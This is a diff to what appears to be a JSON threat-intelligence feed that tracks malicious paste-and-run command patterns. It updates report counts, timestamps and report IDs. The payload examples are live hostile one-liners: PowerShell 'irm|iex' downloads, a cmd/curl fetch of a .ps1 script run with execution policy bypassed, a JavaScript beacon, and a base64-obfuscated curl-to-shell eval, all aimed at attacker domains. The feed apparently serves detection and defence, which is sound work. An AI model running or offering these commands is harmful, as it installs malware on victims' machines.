@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 54,
-    "ReportCount": 54,
+    "DistinctPayloadCount": 55,
+    "ReportCount": 55,
     "FirstSeen": "2026-12-10T11:07:37.893000+00:00",
-    "LastSeen": "2026-12-16T21:16:25.797000+00:00",
+    "LastSeen": "2026-12-17T03:30:38.594000+00:00",
     "ReportIds": [
       "cmxhgdjo901b80oml9tcgwh64",
       "cmxhl1k2x01gq0omlcml28v1f",
@@ -59,7 +59,8 @@
       "cmxprbopr00za0oml0xwsf1gp",
       "cmxq9o62d01860omlg7tu85uv",
       "cmxq9ojx801970omlte5kdc59",
-      "cmxqmrksu02o80oml3q2dadhj"
+      "cmxqmrksu02o80oml3q2dadhj",
+      "cmxr04tgu039f0oml6x35te2y"
     ],
     "PayloadExamples": [
       "irm 'browser.older-codes.beer/043a98a9ce8b5861'|iex;",
@@ -84,6 +85,7 @@
       "irm 'browser.older-codes.beer/86db0d480f04baa3'|iex;",
       "irm 'browser.older-codes.beer/87ec35dd28b5252d'|iex;",
       "irm 'browser.older-codes.beer/88eb7efdbdc4f4c5'|iex;",
+      "irm 'browser.older-codes.beer/9b4b31a27c6bbdfa'|iex;",
       "irm 'browser.older-codes.beer/9f7b128435da6fad'|iex;",
       "irm 'browser.older-codes.beer/a25ac02a05da6597'|iex;",
       "irm 'browser.older-codes.beer/a94404dec7bc940d'|iex;",
@@ -509,6 +511,26 @@
     ]
   },
   {
+    "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 8,
+    "FirstSeen": "2026-12-15T02:46:17.500000+00:00",
+    "LastSeen": "2026-12-17T03:30:08.705000+00:00",
+    "ReportIds": [
+      "cmxo3o2td15fk0omll6wvwvf2",
+      "cmxqzjsnk02zz0omlsr1z9hw6",
+      "cmxqzjtgz030a0omlca6r7fz7",
+      "cmxr025sk034a0omlpcvo2rgb",
+      "cmxr02w6p03600oml8cby34fx",
+      "cmxr03clc037i0omliuk7xun8",
+      "cmxr03z1o03840omlhhny5v7x",
+      "cmxr046f1038p0oml0y83y59d"
+    ],
+    "PayloadExamples": [
+      "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1"
+    ]
+  },
+  {
     "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 6,
@@ -540,6 +562,22 @@
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
+    ]
+  },
+  {
+    "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"<URL>\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg.page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 4,
+    "FirstSeen": "2026-12-16T12:09:01.354000+00:00",
+    "LastSeen": "2026-12-17T03:29:20.103000+00:00",
+    "ReportIds": [
+      "cmxq37luo01550omlynvplhua",
+      "cmxr01ufd033f0omlecmh1mj4",
+      "cmxr02ck9034x0oml7u5vkvh6",
+      "cmxr034wo036l0omlh1m8cs25"
+    ],
+    "PayloadExamples": [
+      "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat"
     ]
   },
   {
@@ -801,32 +839,6 @@
     ],
     "PayloadExamples": [
       "_fa36=bf48d5;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8xYWY1MGJmOTIxYmNiN2I2YzNjOGZhZDE0NzVmZjZlMjQxNWMyZmY4NzdmOWVkZWVkMDM2MjY5ZDk1MjZiYjZhJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
-    ]
-  },
-  {
-    "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-15T02:46:17.500000+00:00",
-    "LastSeen": "2026-12-15T02:46:17.500000+00:00",
-    "ReportIds": [
-      "cmxo3o2td15fk0omll6wvwvf2"
-    ],
-    "PayloadExamples": [
-      "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1"
-    ]
-  },
-  {
-    "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"<URL>\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg.page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-16T12:09:01.354000+00:00",
-    "LastSeen": "2026-12-16T12:09:01.354000+00:00",
-    "ReportIds": [
-      "cmxq37luo01550omlynvplhua"
-    ],
-    "PayloadExamples": [
-      "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat"
     ]
   },
   {
